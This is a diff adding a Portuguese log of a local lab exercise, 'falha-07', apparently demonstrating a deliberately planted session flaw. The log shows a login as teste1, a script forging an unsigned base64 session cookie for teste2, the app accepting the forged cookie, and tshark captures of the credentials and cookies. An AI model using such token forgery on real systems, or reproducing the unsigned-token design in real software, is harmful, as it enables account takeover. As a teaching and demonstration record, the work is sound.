@@ -1,0 +1,40 @@
+# falha-07
+# Data e hora: 05/12/2026 23:01:01
+# Rodado da raiz do repositório na branch falha-7, com o tshark gravando a porta 8080 em lo0
+
+$ git diff --stat
+ app/rotas/contas.py     | 2 +-
+ app/seguranca/sessao.py | 6 +++---
+ compose.yaml            | 1 +
+ 3 files changed, 5 insertions(+), 4 deletions(-)
+
+$ curl -s -D - -o /dev/null -c /tmp/sessao.txt -d "usuario=teste1&senha=senha12345" $URL/login | grep -i set-cookie
+set-cookie: sessao="eyJ1c3VhcmlvIjogInRlc3RlMSIsICJleHAiOiAxNzk2NTI3ODYyfQ==."; Max-Age=1800; Path=/; SameSite=strict
+
+$ python3 falhas/falha7_token.py "$TOKEN" teste2
+Token original: {'usuario': 'teste1', 'exp': 1796527862}
+Token forjado:  eyJ1c3VhcmlvIjogInRlc3RlMiIsICJleHAiOiAxNzk2NTI3ODYyfQ==.
+
+$ curl -s -b "sessao=$TOKEN" $URL/ | grep Logado
+      <span class="perfil-nome">Logado como teste1</span>
+
+$ curl -s -b "sessao=$FORJADO" $URL/ | grep Logado
+      <span class="perfil-nome">Logado como teste2</span>
+
+== tshark parado com Ctrl+C: 36 pacotes capturados ==
+
+$ tshark -r caderno/falhas/saidas/falha-07.pcap -Y http
+    5   0.000120     127.0.0.1 → 127.0.0.1    HTTP 239 POST /login HTTP/1.1  (application/x-www-form-urlencoded)
+    7   0.531340 0.531220    127.0.0.1 → 127.0.0.1    HTTP 308 HTTP/1.1 303 See Other 
+   17   0.861821 0.330481    127.0.0.1 → 127.0.0.1    HTTP 209 GET / HTTP/1.1 
+   19   0.870285 0.008464    127.0.0.1 → 127.0.0.1    HTTP 2802 HTTP/1.1 200 OK  (text/html)
+   29   0.875620 0.005335    127.0.0.1 → 127.0.0.1    HTTP 207 GET / HTTP/1.1 
+   31   0.879137 0.003517    127.0.0.1 → 127.0.0.1    HTTP 2170 HTTP/1.1 200 OK  (text/html)
+
+$ tshark -r caderno/falhas/saidas/falha-07.pcap -Y 'http.request.method == "POST" || http.set_cookie' -T fields -e http.request.uri -e urlencoded-form.value -e http.set_cookie
+/login	teste1,senha12345	
+/login		sessao="eyJ1c3VhcmlvIjogInRlc3RlMSIsICJleHAiOiAxNzk2NTI3ODYyfQ==."; Max-Age=1800; Path=/; SameSite=strict
+
+$ tshark -r caderno/falhas/saidas/falha-07.pcap -Y http.cookie -T fields -e http.request.uri -e http.cookie
+/	sessao="eyJ1c3VhcmlvIjogInRlc3RlMSIsICJleHAiOiAxNzk2NTI3ODYyfQ==."
+/	sessao=eyJ1c3VhcmlvIjogInRlc3RlMiIsICJleHAiOiAxNzk2NTI3ODYyfQ==.
